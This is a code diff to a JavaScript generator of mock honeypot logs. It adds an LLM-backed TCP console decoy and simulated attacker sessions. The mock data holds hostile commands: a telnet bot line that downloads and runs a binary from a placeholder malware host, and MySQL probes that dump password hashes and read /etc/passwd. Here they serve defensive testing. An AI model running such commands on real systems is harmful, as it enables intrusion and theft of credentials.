@@ -68,8 +68,8 @@ const uuid = () => `${hex(8)}-${hex(4)}-4${hex(3)}-${pick(["8", "9", "a", "b"])}
 const iso = (ms) => new Date(ms).toISOString().replace(/\.\d+Z$/, "Z")
 
 // ---------------------------------------------------------------------------
-// Services: the 8 decoys the dev gideon is configured with. Two are LLM-backed
-// (LLMHoneypot plugin): ssh-2222 and http-8081, shown as SSH-LLM / HTTP-LLM.
+// Services: the 9 decoys the dev gideon is configured with. Three are LLM-backed
+// (LLMHoneypot plugin): ssh-2222, http-8081 and tcp-9000, shown as SSH-LLM / HTTP-LLM / TCP-LLM.
 // ---------------------------------------------------------------------------
 const SERVICES = {
   ssh22: { file: "ssh-22.yaml", protocol: "ssh", address: ":22", description: "SSH interactive" },
@@ -78,6 +78,7 @@ const SERVICES = {
   http8080: { file: "http-8080.yaml", protocol: "http", address: ":8080", description: "Apache 401" },
   http8081: { file: "http-8081.yaml", protocol: "http", address: ":8081", description: "REST API LLM" },
   mysql: { file: "tcp-3306.yaml", protocol: "tcp", address: ":3306", description: "MySQL 8.0.29" },
+  tcp9000: { file: "tcp-9000.yaml", protocol: "tcp", address: ":9000", description: "TCP console LLM" },
   telnet: { file: "telnet-23.yaml", protocol: "telnet", address: ":23", description: "TELNET interactive" },
   mcp: { file: "mcp-8000.yaml", protocol: "mcp", address: ":8000", description: "MCP Honeypot" },
 }
@@ -183,6 +184,24 @@ commands:
   - regex: ^(.+)$
     handler: ""
 `,
+  tcp9000: `apiVersion: v1
+protocol: tcp
+address: ":9000"
+description: TCP console LLM
+banner: "console ready\\n> "
+deadlineTimeoutSeconds: 60
+commands:
+  - regex: ^(.+)$
+    plugin: LLMHoneypot
+plugin:
+  llmProvider: ${ACTIVE_LLM.provider}
+  llmModel: ${ACTIVE_LLM.model}
+  host: ${MOCK_LLM}
+  openAISecretKey: "\${${ACTIVE_LLM.keyVar}}"
+  rateLimitEnabled: true
+  rateLimitRequests: 10
+  rateLimitWindowSeconds: 60
+`,
   telnet: `apiVersion: v1
 protocol: telnet
 address: ":23"
@@ -277,6 +296,7 @@ const KINDS = [
   { kind: "ssh-interactive", w: 10 },
   { kind: "telnet-bot", w: 11 },
   { kind: "mysql-prober", w: 9 },
+  { kind: "tcp-llm-prober", w: 4 },
   { kind: "mcp-prober", w: 4 },
   { kind: "multi", w: 4 },
 ]
@@ -348,7 +368,24 @@ const TELNET_PLAYBOOKS = [
   ["cd /tmp || cd /var/run || cd /mnt", "wget http://{mal}/arm7 -O .a", "chmod 777 .a", "./.a telnet.bot", "/bin/busybox DEVBOT"],
   ["cat /proc/mounts", "/bin/busybox ps", "/bin/busybox cat /proc/cpuinfo", "echo -e '\\x47\\x72\\x6f\\x70'"],
 ]
-const MYSQL_PROBES = ["SELECT @@version", "SHOW DATABASES", "\\x16\\x03\\x01\\x00\\xa5", "SELECT user,authentication_string FROM mysql.user", "SET NAMES utf8mb4", "\\x00\\x00\\x00\\x01\\x85\\xa2\\x3f\\x00", "LOAD DATA LOCAL INFILE '/etc/passwd' INTO TABLE t"]
+// Binary probes as gideon logs them: raw bytes decoded as text, so control characters
+// stay and bytes that aren't valid UTF-8 become U+FFFD.
+const TLS_HELLO = "\u0016\u0003\u0001\u0000\ufffd\u0001\u0000\u0000\ufffd\u0003\u0003"
+const BINARY_HANDSHAKE = "\u0000\u0000\u0000\u0001\ufffd\ufffd?\u0000\u0002"
+const MYSQL_PROBES = ["SELECT @@version", "SHOW DATABASES", TLS_HELLO, "SELECT user,authentication_string FROM mysql.user", "SET NAMES utf8mb4", BINARY_HANDSHAKE, "LOAD DATA LOCAL INFILE '/etc/passwd' INTO TABLE t"]
+// Conversations with the LLM-backed TCP console: [input, reply] (an empty reply = none).
+const TCP_LLM_TURNS = [
+  ["help", "Available commands: status, info, config get <key>, users, logs, exit"],
+  ["status", "OK uptime=412d load=0.42 connections=3"],
+  ["info", "console 2.4.1 (build 8812) on x86_64"],
+  ["config get password", "ERR permission denied"],
+  ["users", "admin\nbackup\nmonitor"],
+  ["logs", "2026-12-01 03:12:44 backup completed\n2026-12-01 03:12:45 rotated 4 files"],
+  [TLS_HELLO, ""],
+  ["GET / HTTP/1.1\r\nHost: 198.51.100.9\r\n\r\n", "ERR unknown command 'GET'"],
+  ["config set debug 1", "OK"],
+  ["exit", ""],
+]
 const MCP_CALLS = [
   { method: "initialize", tool: "", params: { protocolVersion: "2025-06-18", clientInfo: { name: "probe-client", version: "0.3" } } },
   { method: "tools/list", tool: "", params: {} },
@@ -540,6 +577,20 @@ function mysqlVisit(a, t) {
   }
 }
 
+/** A conversation with the LLM-backed TCP console: one connection ID across Start, each turn, End. */
+function tcpLlmSession(a, t) {
+  const svc = SERVICES.tcp9000
+  const id = uuid()
+  emit(a, t, svc, { Status: "Start", Msg: "New TCP Session", ID: id })
+  const n = int(2, 6)
+  const turns = [...TCP_LLM_TURNS.slice(0, -1)].sort(() => rand() - 0.5).slice(0, n - 1).concat([TCP_LLM_TURNS.at(-1)])
+  for (const [input, reply] of turns) {
+    t += int(1, 15) * 1000
+    emit(a, t, svc, { Status: "Interaction", Msg: "New TCP Interaction", ID: id, Command: input, CommandOutput: reply, Handler: "LLMHoneypot" })
+  }
+  emit(a, t + int(1, 5) * 1000, svc, { Status: "End", Msg: "End TCP Session", ID: id })
+}
+
 function mcpVisit(a, t) {
   const id = uuid()
   for (const call of MCP_CALLS.slice(0, int(2, MCP_CALLS.length))) {
@@ -556,12 +607,13 @@ function mcpVisit(a, t) {
 }
 
 function visit(a, t) {
-  const k = a.kind === "multi" ? pick(["http-scanner", "ssh-bruter", "telnet-bot", "mysql-prober", "mcp-prober"]) : a.kind
+  const k = a.kind === "multi" ? pick(["http-scanner", "ssh-bruter", "telnet-bot", "mysql-prober", "tcp-llm-prober", "mcp-prober"]) : a.kind
   if (k === "http-scanner") httpVisit(a, t)
   else if (k === "ssh-bruter") sshVisit(a, t, false)
   else if (k === "ssh-interactive") sshVisit(a, t, true)
   else if (k === "telnet-bot") telnetVisit(a, t)
   else if (k === "mysql-prober") mysqlVisit(a, t)
+  else if (k === "tcp-llm-prober") tcpLlmSession(a, t)
   else mcpVisit(a, t)
 }
 
